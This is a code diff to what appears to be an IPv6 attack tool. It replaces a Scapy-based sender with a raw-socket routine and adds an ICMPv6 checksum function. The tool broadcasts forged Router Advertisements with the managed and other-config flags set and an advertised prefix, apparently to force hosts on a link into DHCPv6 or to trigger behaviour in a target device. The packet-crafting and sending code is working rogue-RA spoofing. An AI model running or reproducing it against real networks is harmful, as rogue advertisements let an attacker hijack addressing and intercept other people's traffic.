@@ -113,7 +113,6 @@ def extract_iaid(ia_na):
 
 _ifindex = None
 _ifname = None
-_scapy_iface = None
 _scopeid = None   # IPv6 scope ID for socket ops (may differ from _ifindex on Windows)
 
 
@@ -170,7 +169,7 @@ def _resolve_scopeid_windows():
 
 
 def resolve_interface(iface, ifindex=None):
-    global _ifindex, _ifname, _scapy_iface, _scopeid
+    global _ifindex, _ifname, _scopeid
 
     if IS_WINDOWS:
         if ifindex is not None:
@@ -211,15 +210,6 @@ def resolve_interface(iface, ifindex=None):
         # Resolve the IPv6 scope ID (may differ from InterfaceIndex)
         _resolve_scopeid_windows()
 
-        try:
-            from scapy.arch.windows import get_windows_if_list
-            for i in get_windows_if_list():
-                if i.get('index') == _ifindex or i.get('name') == _ifname:
-                    _scapy_iface = i.get('name', _ifname)
-                    break
-        except Exception:
-            _scapy_iface = _ifname
-
         print(f'  [*] Interface: {_ifname} (index={_ifindex}, '
               f'scopeid={_scopeid})')
         if _scopeid != _ifindex:
@@ -229,7 +219,6 @@ def resolve_interface(iface, ifindex=None):
         _ifname = iface
         _ifindex = socket.if_nametoindex(iface)
         _scopeid = _ifindex
-        _scapy_iface = iface
 
 
 def get_interface_ipv6():
@@ -335,6 +324,16 @@ def _norm6(addr):
     except (OSError, AttributeError, TypeError):
         return None
 
+def icmp6_checksum(packet, source, dest):
+    data = (socket.inet_pton(socket.AF_INET6, source) + socket.inet_pton(socket.AF_INET6, dest)
+            + struct.pack('>II', len(packet), 58) + packet)
+    data += b'\x00' * (len(data) % 2)
+    total = sum(struct.unpack(f'>{len(data) // 2}H', data))
+    while total >> 16:
+        total = (total & 0xffff) + (total >> 16)
+    return packet[:2] + struct.pack('>H', ~total & 0xffff) + packet[4:]
+
+
 def send_ra():
     global _ra_count
     _ra_count += 1
@@ -349,27 +348,19 @@ def send_ra():
 
     if IS_WINDOWS:
         try:
-            from scapy.all import (
-                IPv6, ICMPv6ND_RA, ICMPv6NDOptPrefixInfo,
-                ICMPv6NDOptSrcLLAddr, sendp, Ether
-            )
-            pkt = (Ether(dst=(RA_DEST_MAC or '33:33:00:00:00:01')) /
-                   IPv6(dst=(RA_DEST or 'ff02::1'), hlim=255) /
-                   ICMPv6ND_RA(M=1, O=1, routerlifetime=1800) /
-                   ICMPv6NDOptPrefixInfo(
-                       prefixlen=64, L=1, A=1,
-                       validlifetime=7200, preferredlifetime=3600,
-                       prefix='2001:0d20::') /
-                   ICMPv6NDOptSrcLLAddr(
-                       lladdr=':'.join(f'{b:02x}' for b in mac)))
-            sendp(pkt, iface=_scapy_iface, verbose=False)
-            vprint(f'  [RA#{_ra_count}] Sent via Scapy to ff02::1 on {_scapy_iface} '
-                   f'(M=1 O=1 prefix=2001:0d20::/64 mac={":".join(f"{b:02x}" for b in mac)})')
-        except ImportError:
-            print('[!] Scapy not installed — cannot send RA.')
-            print('    pip install scapy  +  Npcap from npcap.com')
-            print('    Trigger "Test Internet Connection" anyway.')
-            return False
+            source = (get_interface_ipv6() or '').split('%')[0]
+            if not source:
+                print('[!] No IPv6 link-local address, cannot send RA.')
+                return False
+            where = RA_DEST if RA_DEST else 'ff02::1'
+            s = socket.socket(socket.AF_INET6, socket.SOCK_RAW, socket.IPPROTO_ICMPV6)
+            s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_MULTICAST_HOPS, 255)
+            s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_UNICAST_HOPS, 255)
+            s.setsockopt(socket.IPPROTO_IPV6, socket.IPV6_MULTICAST_IF, _scopeid)
+            s.bind((source, 0, 0, _scopeid))
+            s.sendto(icmp6_checksum(ra, source, where), (where, 0, 0, _scopeid))
+            s.close()
+            vprint(f'  [RA#{_ra_count}] Sent {len(ra)}B ICMPv6 RA to {where}%{_scopeid}')
         except Exception as e:
             print(f'[!] RA send failed: {e}')
             return False
